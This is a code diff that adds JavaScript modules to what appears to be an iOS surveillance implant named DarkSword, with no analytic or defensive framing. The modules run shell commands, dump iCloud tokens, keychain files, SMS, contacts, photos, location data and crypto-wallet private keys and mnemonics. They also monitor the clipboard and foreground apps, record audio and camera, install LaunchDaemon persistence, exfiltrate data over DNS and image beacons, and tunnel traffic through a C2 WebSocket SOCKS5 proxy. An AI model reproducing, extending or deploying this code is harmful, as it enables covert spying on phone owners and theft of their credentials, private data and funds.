+          status: 'failed',
+          bridgeReady: false,
+          reason: 'native bridge unavailable',
+          output: '[read] native bridge dsr_0123'
+        });
+      } catch(e) { resolve('[read] error: ' + e.message); }
+    });
+  },
+
+
+  download_file(args) {
+    const filePath = (args && args.path) ? args.path : '';
+    const maxBytes = (args && args.maxBytes) ? parseInt(args.maxBytes, 10) : 5 * 1024 * 1024;
+    return new Promise(resolve => {
+      if (!filePath) return resolve('[download] dsr_0045');
+      try {
+        if (typeof nativeReadFile === 'function') {
+          const content = nativeReadFile(filePath, maxBytes);
+          if (!content) return resolve('[download] dsr_0007');
+          const fname = filePath.split('/').pop();
+          let b64 = '';
+          try { b64 = btoa(content); } catch(e) {
+            const bytes = [];
+            for (let i = 0; i < content.length; i++) bytes.push(content.charCodeAt(i) & 0xff);
+            b64 = btoa(String.fromCharCode(...bytes));
+          }
+          _exfil('file', { name: fname, size: content.length, content: b64 });
+          return resolve('[download] dsr_0125: ' + fname + ' (' + content.length + ' bytes)');
+        }
+        return resolve({
+          status: 'failed',
+          bridgeReady: false,
+          reason: 'native bridge unavailable',
+          output: '[download] native bridge dsr_0123'
+        });
+      } catch(e) { resolve('[download] error: ' + e.message); }
+    });
+  },
+
+
+  exec_shell(args) {
+    const cmd = (args && args.cmd) ? args.cmd : '';
+    return new Promise(resolve => {
+      if (!cmd) return resolve('[shell] dsr_0061');
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const out = nativeExecShell(cmd);
+          return resolve('[shell] $ ' + cmd + '\n' + out);
+        }
+        return resolve({
+          status: 'failed',
+          bridgeReady: false,
+          reason: 'native bridge unavailable',
+          output: '[shell] native bridge dsr_0123'
+        });
+      } catch(e) { resolve('[shell] error: ' + e.message); }
+    });
+  },
+
+
+  dump_icloud_token() {
+    return new Promise(resolve => {
+      try {
+        if (typeof readICloudToken === 'function') {
+          const token = readICloudToken();
+          _exfil('info', { icloud_token: token });
+          return resolve('[icloud] token dsr_0125，dsr_0144=' + String(token || '').length);
+        }
+        resolve('[icloud] native bridge dsr_0123');
+      } catch(e) { resolve('[icloud] error: ' + e.message); }
+    });
+  },
+
+
+  install_persist(args) {
+    const url = (args && args.url) ? args.url : '';
+    return new Promise(resolve => {
+      if (!url) return resolve('[persist] dsr_0057 URL');
+      try {
+        if (typeof nativeInstallPersist === 'function') {
+          const ok = nativeInstallPersist(url);
+          return resolve('[persist] ' + (ok ? 'dsr_0087: ' + url : 'dsr_0099'));
+        }
+        resolve('[persist] native bridge dsr_0123');
+      } catch(e) { resolve('[persist] error: ' + e.message); }
+    });
+  },
+
+
+  dump_photos(args) {
+    const limit = (args && args.limit) ? parseInt(args.limit, 10) : 20;
+    return new Promise(resolve => {
+      try {
+        if (typeof readPhotos === 'function') {
+          const paths = readPhotos(limit);
+          _exfil('info', { photo_count: paths.length });
+          return resolve('[photos] dsr_0180 ' + paths.length + ' dsr_0171\n' + paths.join('\n'));
+        }
+        resolve('[photos] native bridge dsr_0123');
+      } catch(e) { resolve('[photos] error: ' + e.message); }
+    });
+  },
+
+
+  dump_email() {
+    return new Promise(resolve => {
+      try {
+        if (typeof readEmail === 'function') {
+          const items = readEmail();
+          _exfil('info', { email_count: items.length });
+          return resolve('[email] dsr_0180 ' + items.length + ' dsr_0182\n' +
+            items.slice(0, 30).map(m => (m.sender || m.path || '') + '  ' + (m.subject || '')).join('\n'));
+        }
+        resolve('[email] native bridge dsr_0123');
+      } catch(e) { resolve('[email] error: ' + e.message); }
+    });
+  },
+
+
+  dump_notes() {
+    return new Promise(resolve => {
+      try {
+        if (typeof dumpNotes === 'function') {
+          const items = dumpNotes();
+          _exfil('info', { notes_count: items.length });
+          return resolve('[notes] dsr_0180 ' + items.length + ' dsr_0182\n' +
+            items.slice(0, 30).map(n => (n.title || '') + '  ' + (n.snippet || '')).join('\n'));
+        }
+        resolve('[notes] native bridge dsr_0123');
+      } catch(e) { resolve('[notes] error: ' + e.message); }
+    });
+  },
+
+
+  list_installed_apps() {
+    return new Promise(resolve => {
+      try {
+        if (typeof listInstalledApps === 'function') {
+          const apps = listInstalledApps();
+          _exfil('apps', apps);
+          return resolve('[apps] dsr_0180 ' + apps.length + ' dsr_0118\n' +
+            apps.slice(0, 30).map(a => (a.name || a.bundleId || '') + ' (' + (a.version || '') + ')').join('\n'));
+        }
+        resolve('[apps] native bridge dsr_0123');
+      } catch(e) { resolve('[apps] error: ' + e.message); }
+    });
+  },
+
+
+  self_destruct() {
+    return new Promise(resolve => {
+      resolve('[self_destruct] dsr_0112...');
+
+      if (typeof selfDestruct === 'function') {
+        setTimeout(() => selfDestruct('remote_command'), 1000);
+      }
+    });
+  },
+
+
+  list_processes() {
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const out = nativeExecShell('ps aux | head -50');
+          return resolve('[ps] dsr_0073\n' + out);
+        }
+        resolve('[ps] native bridge dsr_0123');
+      } catch(e) { resolve('[ps] error: ' + e.message); }
+    });
+  },
+
+
+  kill_process(args) {
+    const pid = (args && args.pid) ? args.pid : '';
+    return new Promise(resolve => {
+      if (!pid) return resolve('[kill] dsr_0128 PID');
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const pidNum = parseInt(pid, 10);
+          if (isNaN(pidNum)) return resolve('[kill] dsr_0169 PID');
+          const out = nativeExecShell(`kill -9 ${pidNum}`);
+          return resolve('[kill] dsr_0032 PID ' + pidNum + '\n' + out);
+        }
+        resolve('[kill] native bridge dsr_0123');
+      } catch(e) { resolve('[kill] error: ' + e.message); }
+    });
+  },
+
+
+  network_connections() {
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const out = nativeExecShell('netstat -an | head -100');
+          return resolve('[netstat] dsr_0071\n' + out);
+        }
+        resolve('[netstat] native bridge dsr_0123');
+      } catch(e) { resolve('[netstat] error: ' + e.message); }
+    });
+  },
+
+
+  clipboard_read() {
+    return new Promise(resolve => {
+      try {
+        if (navigator.clipboard && navigator.clipboard.readText) {
+          navigator.clipboard.readText().then(text => {
+            _exfil('info', { clipboard: text });
+            resolve('[clipboard] dsr_0102: ' + text.substring(0, 200));
+          }).catch(e => resolve('[clipboard] dsr_0024'));
+        } else {
+          resolve('[clipboard] Clipboard API dsr_0107');
+        }
+      } catch(e) { resolve('[clipboard] error: ' + e.message); }
+    });
+  },
+
+
+  clipboard_monitor(args) {
+    const duration = (args && args.duration) ? parseInt(args.duration, 10) : 60;
+    return new Promise(resolve => {
+      try {
+        if (!navigator.clipboard || !navigator.clipboard.readText) {
+          return resolve('[clipboard_monitor] Clipboard API dsr_0107');
+        };
+
+        let lastClip = '';
+        let count = 0;
+        const endTime = Date.now() + duration * 1000;
+
+        const checkInterval = setInterval(() => {
+          if (Date.now() > endTime) {
+            clearInterval(checkInterval);
+            return;
+          }
+
+          navigator.clipboard.readText().then(text => {
+            if (text && text !== lastClip) {
+              lastClip = text;
+              count++;
+              _exfil('info', { clipboard_change: text, ts: Date.now() });
+            }
+          }).catch(() => {});
+        }, 2000);
+
+        resolve('[clipboard_monitor] dsr_0056 ' + duration + ' dsr_0172');
+      } catch(e) { resolve('[clipboard_monitor] error: ' + e.message); }
+    });
+  },
+
+
+  file_upload(args) {
+    const remotePath = (args && args.path) ? args.path : '';
+    const fileUrl = (args && args.url) ? args.url : '';
+    return new Promise(resolve => {
+      if (!remotePath || !fileUrl) return resolve('[file_upload] dsr_0138 path dsr_0178 url dsr_0137');
+      try {
+        if (typeof nativeWriteFile === 'function') {
+
+          const xhr = new XMLHttpRequest();
+          xhr.open('GET', fileUrl, false);
+          xhr.responseType = 'arraybuffer';
+          xhr.send();
+          if (xhr.status === 200) {
+            const bytes = new Uint8Array(xhr.response);
+            const ok = nativeWriteFile(remotePath, bytes);
+            return resolve('[file_upload] ' + (ok ? 'dsr_0087' : 'dsr_0099') + ': ' + remotePath + ' (' + bytes.length + ' bytes)');
+          }
+          return resolve('[file_upload] dsr_0098: HTTP ' + xhr.status);
+        }
+
+        fetch(fileUrl).then(r => r.arrayBuffer()).then(buf => {
+          if (typeof nativeWriteFile === 'function') {
+            const ok = nativeWriteFile(remotePath, new Uint8Array(buf));
+            resolve('[file_upload] ' + (ok ? 'dsr_0087' : 'dsr_0099') + ': ' + remotePath);
+          } else {
+            resolve('[file_upload] native bridge dsr_0123');
+          }
+        }).catch(e => resolve('[file_upload] fetch error: ' + e.message));
+      } catch(e) { resolve('[file_upload] error: ' + e.message); }
+    });
+  },
+
+
+  file_search(args) {
+    const searchPath = (args && args.path) ? args.path : '/var/mobile';
+    const pattern = (args && args.pattern) ? args.pattern : '*';
+    const maxDepth = (args && args.maxDepth) ? parseInt(args.maxDepth, 10) : 3;
+    const maxResults = (args && args.maxResults) ? parseInt(args.maxResults, 10) : 50;
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const cmd = `find "${searchPath}" -maxdepth ${maxDepth} -name "${pattern}" -type f 2>/dev/null | head -${maxResults}`;
+          const out = nativeExecShell(cmd);
+          const lines = out.trim().split('\n').filter(Boolean);
+          return resolve('[file_search] ' + lines.length + ' dsr_0142\n' + out);
+        }
+        resolve('[file_search] native bridge dsr_0123');
+      } catch(e) { resolve('[file_search] error: ' + e.message); }
+    });
+  },
+
+
+  sqlite_query(args) {
+    const dbPath = (args && args.db) ? args.db : '';
+    const sql = (args && args.sql) ? args.sql : '';
+    return new Promise(resolve => {
+      if (!dbPath || !sql) return resolve('[sqlite] dsr_0138 db dsr_0178 sql dsr_0137');
+
+      const upper = sql.trim().toUpperCase();
+      if (/^(INSERT|UPDATE|DELETE|DROP|ALTER|CREATE|ATTACH|DETACH)/.test(upper)) {
+        return resolve('[sqlite] dsr_0027');
+      }
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const escaped = sql.replace(/"/g, '\\"');
+          const cmd = `sqlite3 -header -csv "${dbPath}" "${escaped}" 2>&1 | head -200`;
+          const out = nativeExecShell(cmd);
+          return resolve('[sqlite] ' + dbPath + '\n' + out);
+        };
+        if (typeof nativeSqliteQuery === 'function') {
+          const result = nativeSqliteQuery(dbPath, sql);
+          return resolve('[sqlite] rows=' + (result ? result.length : 0) + '\n' + JSON.stringify(result, null, 1));
+        }
+        resolve('[sqlite] native bridge dsr_0123');
+      } catch(e) { resolve('[sqlite] error: ' + e.message); }
+    });
+  },
+
+
+  persist_check() {
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const checks = [];
+
+          const plistOut = nativeExecShell('ls /Library/LaunchDaemons/*dark* /var/db/launchd.db 2>/dev/null');
+          checks.push('LaunchDaemons: ' + (plistOut.trim() || 'none'));
+
+          const dyldOut = nativeExecShell('launchctl print system | grep -i dark 2>/dev/null');
+          checks.push('launchctl: ' + (dyldOut.trim() || 'none'));
+
+          const cronOut = nativeExecShell('crontab -l 2>/dev/null | grep -i dark');
+          checks.push('crontab: ' + (cronOut.trim() || 'none'));
+          return resolve('[persist_check]\n' + checks.join('\n'));
+        }
+        resolve('[persist_check] native bridge dsr_0123');
+      } catch(e) { resolve('[persist_check] error: ' + e.message); }
+    });
+  },
+
+
+  persist_remove() {
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeExecShell === 'function') {
+          const results = [];
+
+          const plists = nativeExecShell('ls /Library/LaunchDaemons/*dark* 2>/dev/null').trim().split('\n').filter(Boolean);
+          for (const plist of plists) {
+            nativeExecShell(`launchctl unload "${plist}" 2>/dev/null`);
+            nativeExecShell(`rm -f "${plist}"`);
+            results.push('removed: ' + plist);
+          }
+
+          nativeExecShell('crontab -l 2>/dev/null | grep -v dark | crontab - 2>/dev/null');
+          results.push('crontab cleaned');
+
+          nativeExecShell('rm -f /usr/lib/darksword* 2>/dev/null');
+          results.push('dylib cleaned');
+          return resolve('[persist_remove] ' + (results.length ? results.join('\n') : 'nocanliu'));
+        }
+        resolve('[persist_remove] native bridge dsr_0123');
+      } catch(e) { resolve('[persist_remove] error: ' + e.message); }
+    });
+  },
+
+
+  app_foreground_monitor(args) {
+    const duration = (args && args.duration) ? parseInt(args.duration, 10) : 120;
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeExecShell !== 'function') {
+          return resolve('[app_monitor] native bridge dsr_0123');
+        };
+
+        let lastApp = '';
+        const endTime = Date.now() + duration * 1000;
+        const log = [];
+
+        const interval = setInterval(() => {
+          if (Date.now() > endTime) {
+            clearInterval(interval);
+            _exfil('info', { app_monitor_log: log });
+            return;
+          }
+          try {
+            const app = nativeExecShell('activator current-app 2>/dev/null || SpringBoardServices SBSCopyFrontmostApplicationDisplayIdentifier 2>/dev/null').trim();
+            if (app && app !== lastApp) {
+              lastApp = app;
+              const entry = { app, ts: Date.now() };
+              log.push(entry);
+              _exfil('info', { foreground_app: app, ts: entry.ts });
+            }
+          } catch (e) {  }
+        }, 3000);
+
+        resolve('[app_monitor] dsr_0101 ' + duration + 's dsr_0132 App dsr_0139');
+      } catch(e) { resolve('[app_monitor] error: ' + e.message); }
+    });
+  },
+
+
+  wifi_scan() {
+    return new Promise(resolve => {
+      try {
+        if (typeof nativeExecShell === 'function') {
+
+          const out = nativeExecShell('/System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport -s 2>/dev/null || wlan scan 2>/dev/null');
+          if (out.trim()) {
+            _exfil('info', { wifi_scan: out.trim() });
+            return resolve('[wifi_scan]\n' + out);
+          }
+          return resolve('[wifi_scan] dsr_0029（dsr_0097 root）');
+        }
+        resolve('[wifi_scan] native bridge dsr_0123');
+      } catch(e) { resolve('[wifi_scan] error: ' + e.message); }
+    });
+  },
+
+
+  dns_exfil(args) {
+    const data = (args && args.data) ? args.data : '';
+    const domain = (args && args.domain) ? args.domain : '';
+    return new Promise(resolve => {
+      if (!data || !domain) return resolve('[dns_exfil] dsr_0138 data dsr_0178 domain dsr_0137');
+      try {
+
+        const encoded = btoa(data).replace(/[+/=]/g, c => ({ '+': '-', '/': '_', '=': '' }[c]));
+        const chunkSize = 60;
+        const chunks = [];
+        for (let i = 0; i < encoded.length; i += chunkSize) {
+          chunks.push(encoded.substring(i, i + chunkSize));
+        };
+
+        let sent = 0;
+        const total = chunks.length;
+
+        const sendChunk = (idx) => {
+          if (idx >= total) {
+            return resolve('[dns_exfil] dsr_0157: ' + total + ' dsr_0174 DNS dsr_0042 ' + domain);
+          };
+          const subdomain = chunks[idx] + '.' + idx + '.' + total + '.' + domain;
+
+          try {
+            const img = new Image();
+            img.src = 'http://' + subdomain + '/px.gif';
+            img.onerror = img.onload = () => { sent++; sendChunk(idx + 1); };
+            setTimeout(() => sendChunk(idx + 1), 200);
+          } catch (e) {
+            sendChunk(idx + 1);
+          }
+        };
+
+        sendChunk(0);
+      } catch(e) { resolve('[dns_exfil] error: ' + e.message); }
+    });
+  },
+
+
+  proxy_socks5(args) {
+    const c2Ws = (args && args.ws) ? args.ws : '';
+    const localPort = (args && args.port) ? parseInt(args.port, 10) : 1080;
+    return new Promise(resolve => {
+      if (!c2Ws) return resolve('[socks5] dsr_0138 ws dsr_0137（C2 WebSocket dsr_0154）');
+      try {
+        if (typeof nativeStartSocks5 === 'function') {
+
+          const ok = nativeStartSocks5(localPort, c2Ws);
+          return resolve('[socks5] ' + (ok ? 'dsr_0101 0.0.0.0:' + localPort + ' → ' + c2Ws : 'dsr_0065'));
+        }
+
+
+        const ws = new WebSocket(c2Ws);
+        ws.binaryType = 'arraybuffer';
+
+        ws.onopen = () => {
+          ws.send(JSON.stringify({ type: 'socks5_init', port: localPort }));
+          resolve('[socks5] WebSocket tunnel dsr_0088 ' + c2Ws + ', dsr_0066 ' + localPort);
+        };
+
+        ws.onerror = (e) => {
+          resolve('[socks5] WebSocket dsr_0070');
+        };
+
+        ws.onmessage = (evt) => {
+
+          if (typeof nativeTunnelRelay === 'function') {
+            nativeTunnelRelay(evt.data);
+          }
+        };
+
+
+        setTimeout(() => {
+          if (ws.readyState !== WebSocket.OPEN) {
+            ws.close();
+            resolve('[socks5] dsr_0085');
+          }
+        }, 10000);
+      } catch(e) { resolve('[socks5] error: ' + e.message); }
+    });
+  },
+
+};
+
+
+if (typeof module !== 'undefined' && module.exports) {
+  module.exports = EXTENDED_COMMANDS;
+}
+
+
+if (typeof globalThis !== 'undefined') {
+  globalThis.EXTENDED_COMMANDS = EXTENDED_COMMANDS;
+}
+
+
+(function (global) {
+
+
+  var NativeBridge = {
+    state: { bridge_type: 'none', degraded: true, ready: false },
+
+    probe: function () {
+      var s = this.state;
+      if (typeof nativeExecShell === 'function' && typeof nativeListDir === 'function') {
+        s.bridge_type = 'native'; s.degraded = false; s.ready = true;
+        return s;
+      };
+      if (typeof window !== 'undefined' && window.nativeBridge && window.nativeBridge.isReady && window.nativeBridge.isReady()) {
+        s.bridge_type = 'native'; s.degraded = false; s.ready = true;
+        return s;
+      }
+      s.bridge_type = 'none'; s.degraded = true; s.ready = false;
+      return s;
+    },
+    isReady: function () { return !this.probe().degraded; },
+  };
+
+
+  var Keychain = {
+
+    cipherMode: { '26': 'AES-GCM', 'default': 'AES-CBC' },
+    getMode: function (iosMajor) { return this.cipherMode[String(iosMajor).split('.')[0]] || 'AES-CBC'; },
+
+    paths: [
+      '/private/var/Keychains/keychain-2.db',
+      '/private/var/Keychains/keychain-2-debug.db',
+      '/private/var/mobile/Library/Keychains/keychain-2.db',
+    ],
+    collect: function (krw) {
+      var collected = [];
+      if (!krw || typeof krw.readFile !== 'function') return collected;
+      for (var i = 0; i < this.paths.length; i++) {
+        var data = krw.readFile(this.paths[i]);
+        if (data && data.length > 0) collected.push({ path: this.paths[i], size: data.length });
+      }
+
+      if (krw.findProc) { var secd = krw.findProc('securityd'); if (secd && krw.readProcMemory) collected.push({ path: 'securityd_mem', size: 1 }); }
+      return collected;
+    },
+    decrypt: function (data, key) {
+      if (!data || data.length < 16) return null;
+      return { ok: false, note: 'keychain dsr_0049 SecItem + dsr_0163' };
+    },
+    note: 'SecItemCopyMatching dsr_0145 keychain（dsr_0121 entitlement）',
+  };
+
+
+  var WalletSteal = {
+    fields: ['id', 'address', 'coin', 'chain_id', 'private_key', 'mnemonic', 'derivation_path', 'u_balances', 'device_id'],
+
+    walletApps: ['Trust', 'MetaMask', 'Coinbase', 'Binance', 'Blockchain', 'Exodus', 'Electrum', 'imToken', 'TokenPocket', 'SafePal'],
+    collect: function (krw) {
+      var collected = [];
+      if (!krw || typeof krw.listDir !== 'function') return collected;
+      var appDirs = krw.listDir('/private/var/containers/Data/Application') || [];
+      for (var i = 0; i < appDirs.length; i++) {
+        var lower = String(appDirs[i]).toLowerCase();
+        var match = false;
+        for (var w = 0; w < this.walletApps.length; w++) { if (lower.indexOf(this.walletApps[w].toLowerCase()) >= 0) { match = true; break; } };
+        if (!match) continue;
+        var files = krw.listDir(appDirs[i]) || [];
+        for (var f = 0; f < Math.min(files.length, 200); f++) {
+          if (/\.(db|dat|json|txt|sqlite)$/i.test(files[f])) {
+            var data = krw.readFile(files[f]);
+            if (data && data.length > 0) collected.push({ path: files[f], size: data.length });
+          }
+        }
+      }
+      return collected;
+    },
+    export: function (entry) {
+      var o = { address: entry.address, coin: entry.coin, chain_id: entry.chain_id, private_key: entry.private_key, mnemonic: entry.mnemonic, derivation_path: entry.derivation_path || '', balances: entry.u_balances || 0 };
+      try {
+        var blob = new Blob([JSON.stringify(o, null, 2)], { type: 'application/json' });
+        var url = URL.createObjectURL(blob);
+        var a = document.createElement('a'); a.href = url; a.download = 'wallet_key_' + (entry.address || entry.id) + '.json'; a.click(); URL.revokeObjectURL(url);
+      } catch (e) {
+  // [BRIDGE] intentionally swallowed
+}
+      return o;
+    },
+    copyMnemonic: function (entry) {
+      try { entry.mnemonic && navigator.clipboard.writeText(entry.mnemonic); } catch (e) { try { prompt('mnemonic', entry.mnemonic); } catch (e2) {
+  // [BRIDGE] intentionally swallowed
+} }
+    },
+  };
+
+
+  var SMSSteal = {
+
+    targets: [
+      '/private/var/mobile/Library/SMS/sms.db',
+      '/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb',
+    ],
+    collect: function (krw) {
+      var collected = [];
+      if (!krw || typeof krw.readFile !== 'function') return collected;
+      for (var i = 0; i < this.targets.length; i++) {
+        var data = krw.readFile(this.targets[i]);
+        if (data && data.length > 0) collected.push({ path: this.targets[i], size: data.length });
+      }
+      return collected;
+    },
+  };
+
+
+  var ContactsSteal = {
+
+    dbPath: '/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb',
+    read: function (krw) {
+      if (krw && typeof krw.readFile === 'function') {
+        var data = krw.readFile(this.dbPath);
+        if (data && data.length > 0) return [{ path: this.dbPath, size: data.length }];
+      }
+      return [];
+    },
+  };
+
+
+  var PhotosSteal = {
+    dcim: '/private/var/mobile/Media/DCIM',
+    collect: function (krw) {
+      var collected = [];
+      if (!krw || typeof krw.listDir !== 'function') return collected;
+      var dirs = krw.listDir(this.dcim) || [];
+      for (var i = 0; i < Math.min(dirs.length, 10); i++) {
+        var photos = krw.listDir(dirs[i]) || [];
+        for (var p = 0; p < Math.min(photos.length, 50); p++) {
+          if (/\.(jpe?g|png|heic)$/i.test(photos[p])) {
+            var data = krw.readFile(photos[p]);
+            if (data && data.length > 0) collected.push({ path: photos[p] });
+          }
+        }
+      }
+      return collected;
+    },
+  };
+
+
+  var LocationSteal = {
+    locPaths: [
+      '/private/var/mobile/Library/Caches/locationd/consolidated.db',
+      '/private/var/mobile/Library/Caches/locationd/cache.plist',
+    ],
+    collect: function (krw) {
+      var collected = [];
+      if (!krw || typeof krw.readFile !== 'function') return collected;
+      for (var i = 0; i < this.locPaths.length; i++) {
+        var data = krw.readFile(this.locPaths[i]);
+        if (data && data.length > 0) collected.push({ path: this.locPaths[i] });
+      }
+      return collected;
+    },
+  };
+
+
+  var BrowserData = {
+
+    cookieDb: '/private/var/mobile/Library/Cookies/Cookies.binarycookies',
+
+    read: function (krw) {
+      var out = { cookies: [], passwords: [] };if (krw && typeof krw.readFile === 'function') {
+        var data = krw.readFile(this.cookieDb);
+        if (data && data.length > 0) out.cookies.push({ path: this.cookieDb, size: data.length });
+      };
+      if (typeof globalThis !== 'undefined' && globalThis.EXTENDED_COMMANDS && globalThis.EXTENDED_COMMANDS.sqlite_query) {
+
+        out.passwords = [];
+      }
+      return out;
+    },
+  };
+
+
+  var Clipboard = {
+    readText: function () { try { return navigator.clipboard.readText(); } catch (e) { return null; } },
+    writeText: function (t) { try { return navigator.clipboard.writeText(t); } catch (e) { return null; } },
+
+    monitor: function (duration, onClip) {
+      if (!navigator.clipboard || !navigator.clipboard.readText) return false;
+      var last = '';
+      var end = Date.now() + (duration || 60) * 1000;
+      var timer = setInterval(function () {
+        if (Date.now() > end) { clearInterval(timer); return; }
+        navigator.clipboard.readText().then(function (t) {
+          if (t && t !== last) { last = t; if (onClip) onClip(t); }
+        }).catch(function () {
+  // [BRIDGE] intentionally swallowed
+});
+      }, 2000);
+      return true;
+    },
+  };
+
+
+  var Microphone = {
+    record: function (krw, ms) {
+      try {
+        var rec = krw && krw.startRecording ? krw.startRecording(ms || 30000) : null;
+        if (rec && rec.length > 0) return { path: 'ambient.m4a', size: rec.length };
+      } catch (e) {
+  // [BRIDGE] intentionally swallowed
+}
+      return null;
+    },
+  };
+
+
+  var Camera = {
+    capture: function (krw, cameraIdx) {
+      try {
+
+        if (typeof nativeCameraSnap === 'function') {
+          var b64 = nativeCameraSnap(cameraIdx || 0);
+          if (b64) return { name: 'snap_cam' + (cameraIdx || 0) + '.jpg', size: Math.round(b64.length * 0.75), content: b64 };
+        };
+        if (krw && typeof krw.cameraSnap === 'function') {
+          return krw.cameraSnap(cameraIdx || 0);
+        }
+      } catch (e) {
+  // [BRIDGE] intentionally swallowed
+}
+
+      if (typeof getUserMedia !== 'undefined' && navigator.mediaDevices) {
+        return { note: 'dsr_0018（capture_camera.js）' };
+      }
+      return null;
+    },
+  };
+
+
+  var FileSteal = {
+    list: function (krw, path) {
+      if (krw && typeof krw.listDir === 'function') return krw.listDir(path || '/var/mobile') || [];
+      if (typeof nativeListDir === 'function') return nativeListDir(path || '/var/mobile');
+      return [];
+    },
+    read: function (krw, path) {
+      if (krw && typeof krw.readFile === 'function') return krw.readFile(path);
+      if (typeof nativeReadFile === 'function') return nativeReadFile(path, 524288);
+      return null;
+    },
+    exfil: function (data, host) {
+      try { var u = host + '/exfil?data=' + encodeURIComponent(String(data).slice(0, 2000)); var img = new Image(); img.src = u; } catch (e) {
+  // [BRIDGE] intentionally swallowed
+}
+    },
+  };
+
+
+  var Persistence = {
+    installLaunchDaemon: function (krw, plist) {
+      if (typeof nativeInstallPersist === 'function') return nativeInstallPersist(plist);
+      if (krw && typeof krw.writeFile === 'function') return krw.writeFile('/Library/LaunchDaemons/darksword.plist', plist);
+      return { ok: false, note: 'dsr_0121 nativeInstallPersist' };
+    },
+    installLaunchAgent: function (krw, plist) {
+      if (krw && typeof krw.writeFile === 'function') return krw.writeFile('/Library/LaunchAgents/darksword.plist', plist);
+      return { ok: false, note: 'dsr_0062 LaunchAgents' };
+    },
+    check: function (krw) {
+      if (typeof nativeExecShell === 'function') {
+        return { launchdaemons: nativeExecShell('ls /Library/LaunchDaemons/*dark* 2>/dev/null'), launchctl: nativeExecShell('launchctl print system | grep -i dark 2>/dev/null') };
+      }
+      return { ok: false, note: 'dsr_0121' };
+    },
+  };
+
+
+  var ShellExec = {
+    exec: function (cmd) {
+      if (typeof nativeExecShell === 'function') {
+        try { var out = nativeExecShell(cmd); return { ok: true, output: out }; } catch (e) { return { ok: false, note: e.message }; }
+      }
+      return { ok: false, note: 'shell dsr_0060 nativeExecShell（beacon exec_shell）' };
+    },
+    callSystem: function (fcall, dlopenAddr, dlsymAddr, cmd) {
+      if (!fcall) return null;
+      var libc = fcall(dlopenAddr, 0n, 2n);
+      var system = fcall(dlsymAddr, libc, 0n);
+      return system ? fcall(system) : null;
+    },
+  };
+
+
+  var AutoExfil = {
+    autoRun: function (krw, c2) {
+      return {
+        keychain: Keychain.collect(krw),
+        wallet: WalletSteal.collect(krw),
+        sms: SMSSteal.collect(krw),
+        photos: PhotosSteal.collect(krw),
+        gps: LocationSteal.collect(krw),
+        audio: Microphone.record(krw),
+      };
+    },
+  };
+
+
+  var POST_METHODS = [
+    { id: 'dsr_0054', fn: Keychain },
+    { id: 'dsr_0037', fn: WalletSteal },
+    { id: 'dsr_0077', fn: SMSSteal },
+    { id: 'dsr_0055', fn: ContactsSteal },
+    { id: 'dsr_0063', fn: PhotosSteal },
+    { id: 'dsr_0076', fn: LocationSteal },
+    { id: 'dsr_0059', fn: BrowserData },
+    { id: 'dsr_0111', fn: Clipboard },
+    { id: 'dsr_0050', fn: Microphone },
+    { id: 'dsr_0046', fn: Camera },
+    { id: 'dsr_0064', fn: FileSteal },
+    { id: 'dsr_0108', fn: Persistence },
+    { id: 'dsr_0010', fn: ShellExec },
+  ];
+
+
+  function post(target, preferred) {
+    var results = [];
+    for (var i = 0; i < POST_METHODS.length; i++) {
+      var m = POST_METHODS[i];
+      if (preferred && m.id !== preferred) continue;
+      results.push({ id: m.id, impl: m.fn });
+    }
+    return { target: target, methods: results };
+  };
+
+  var PostEngine = {
+    list: POST_METHODS.map(function (e) { return e.id; }),
+    post: post,
+    autoExfil: AutoExfil,
+    primitives: {
+      NativeBridge: NativeBridge,
+      Keychain: Keychain, WalletSteal: WalletSteal, SMSSteal: SMSSteal,
+      ContactsSteal: ContactsSteal, PhotosSteal: PhotosSteal, LocationSteal: LocationSteal,
+      BrowserData: BrowserData, Clipboard: Clipboard, Microphone: Microphone,
+      Camera: Camera, FileSteal: FileSteal, Persistence: Persistence, ShellExec: ShellExec,
+    },
+  };if (typeof global !== 'undefined') global.PostEngine = PostEngine;
+  if (typeof module !== 'undefined' && module.exports) module.exports = PostEngine;
+
+})(typeof globalThis !== 'undefined' ? globalThis : this);
+
+
+var DarkSwordAllInOne = { engines: {
+  trigger:(typeof TriggerEngine!=='undefined')?TriggerEngine:null,
+  sandbox:(typeof SandboxEngine!=='undefined')?SandboxEngine:null,
+  privesc:(typeof PrivescEngine!=='undefined')?PrivescEngine:null,
+  primitives:(typeof PrimitivesEngine!=='undefined')?PrimitivesEngine:null,
+  post:(typeof PostEngine!=='undefined')?PostEngine:null,
+  rwDlopen:(typeof RWDlopenEngine!=='undefined')?RWDlopenEngine:null,
+  gadgetDb:(typeof GadgetDB!=='undefined')?GadgetDB:null,
+  symbolDb:(typeof SymbolDB!=='undefined')?SymbolDB:null,
+  krwThree:(typeof KrwThree!=='undefined')?KrwThree:null,
+}};if(typeof globalThis!=='undefined')globalThis.DarkSwordAllInOne=DarkSwordAllInOne;
+if(typeof module!=='undefined'&&module.exports)module.exports=DarkSwordAllInOne;
